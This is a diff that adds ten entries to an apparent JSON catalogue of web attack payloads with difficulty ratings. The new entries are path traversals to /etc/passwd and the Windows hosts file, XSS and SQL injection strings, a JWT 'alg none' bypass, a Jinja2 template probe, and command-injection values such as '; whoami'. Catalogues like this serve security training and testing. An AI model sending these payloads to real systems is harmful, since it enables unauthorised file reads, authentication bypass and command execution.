@@ -34,5 +34,95 @@
     "description": "Union-based SQL injection",
     "difficulty": "Hard",
     "tags": ["union", "database"]
-  }
+  },
+  {
+    "id": 5,
+    "category": "lfi",
+    "name": "Linux passwd",
+    "payload": "../../../../etc/passwd",
+    "description": "Basic local file inclusion traversal",
+    "difficulty": "Medium",
+    "tags": ["linux", "traversal"]
+  },
+{
+  "id": 6,
+  "category": "xss",
+  "name": "SVG Onload",
+  "payload": "<svg onload=alert(1)>",
+  "description": "SVG-based XSS payload",
+  "difficulty": "Medium",
+  "tags": ["svg", "onload"]
+},
+{
+  "id": 7,
+  "category": "xss",
+  "name": "Iframe JavaScript",
+  "payload": "<iframe src='javascript:alert(1)'></iframe>",
+  "description": "Iframe JavaScript execution",
+  "difficulty": "Hard",
+  "tags": ["iframe", "javascript"]
+},
+{
+  "id": 8,
+  "category": "sqli",
+  "name": "SQL Comment Bypass",
+  "payload": "admin' --",
+  "description": "Comment truncation authentication bypass",
+  "difficulty": "Easy",
+  "tags": ["comments", "auth"]
+},
+{
+  "id": 9,
+  "category": "sqli",
+  "name": "Time Based SQLi",
+  "payload": "'; WAITFOR DELAY '0:0:5' --",
+  "description": "Time delay SQL injection payload",
+  "difficulty": "Hard",
+  "tags": ["blind", "time-based"]
+},
+{
+  "id": 10,
+  "category": "lfi",
+  "name": "Windows Hosts File",
+  "payload": "../../../../windows/system32/drivers/etc/hosts",
+  "description": "Windows LFI traversal",
+  "difficulty": "Medium",
+  "tags": ["windows", "traversal"]
+},
+{
+  "id": 11,
+  "category": "jwt",
+  "name": "JWT None Algorithm",
+  "payload": "{\"alg\":\"none\"}",
+  "description": "JWT none algorithm bypass",
+  "difficulty": "Medium",
+  "tags": ["jwt", "auth"]
+},
+{
+  "id": 12,
+  "category": "ssti",
+  "name": "Jinja2 SSTI",
+  "payload": "{{7*7}}",
+  "description": "Simple SSTI payload for Jinja2",
+  "difficulty": "Easy",
+  "tags": ["ssti", "jinja2"]
+},
+{
+  "id": 13,
+  "category": "rce",
+  "name": "Linux Command Injection",
+  "payload": "; whoami",
+  "description": "Basic command injection",
+  "difficulty": "Medium",
+  "tags": ["rce", "linux"]
+},
+{
+  "id": 14,
+  "category": "rce",
+  "name": "Ping Injection",
+  "payload": "&& ping 127.0.0.1",
+  "description": "Command chaining injection",
+  "difficulty": "Hard",
+  "tags": ["ping", "command"]
+}
 ]
